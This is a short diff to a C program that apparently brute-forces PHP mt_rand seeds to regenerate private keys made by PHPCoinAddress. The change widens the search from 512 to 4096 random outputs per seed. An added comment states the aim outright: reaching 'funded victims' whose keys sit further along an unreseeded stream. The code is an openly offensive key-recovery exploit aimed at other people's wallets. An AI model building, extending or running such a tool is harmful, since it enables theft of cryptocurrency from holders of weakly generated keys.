@@ -659,13 +659,13 @@ int main(int argc, char **argv) {
     int mt_off = 0;
     { const char *e = getenv("MT_OFF"); if (e && *e) mt_off = atoi(e); }
     if (mt_off < 0) mt_off = 0;
-    if (mt_off > 480) mt_off = 480;
+    if (mt_off > 4064) mt_off = 4064;
     int phpco_n = 1;
     if (is_phpco) {
         const char *p = argv[1] + 5 + (phpco_new ? 1 : 0);
         if (*p >= '0' && *p <= '9') phpco_n = atoi(p);
         if (phpco_n < 1) phpco_n = 1;
-        if (mt_off + phpco_n * 32 > 512) phpco_n = (512 - mt_off) / 32;
+        if (mt_off + phpco_n * 32 > 4096) phpco_n = (4096 - mt_off) / 32;
         if (phpco_n < 1) phpco_n = 1;
     }
     int is_mtlow = strncmp(argv[1], "mtlow", 5) == 0;
@@ -928,9 +928,12 @@ int main(int argc, char **argv) {
                 continue;
             }
             if (is_phpco) {
-                uint32_t s1[512];
+                /* Up to 128 keys (4096 mt outputs) per seed: PHPCoinAddress
+                 * shops that never reseeded produced many addresses from one
+                 * stream, and funded victims can sit far past the 16th key. */
+                uint32_t s1[4096];
                 int total = mt_off + phpco_n * 32;
-                if (total > 512) total = 512;
+                if (total > 4096) total = 4096;
                 php_s1_stream(s, s1, total, !phpco_new);
                 for (int k = 0; k < phpco_n; k++) {
                     int base = mt_off + k * 32;
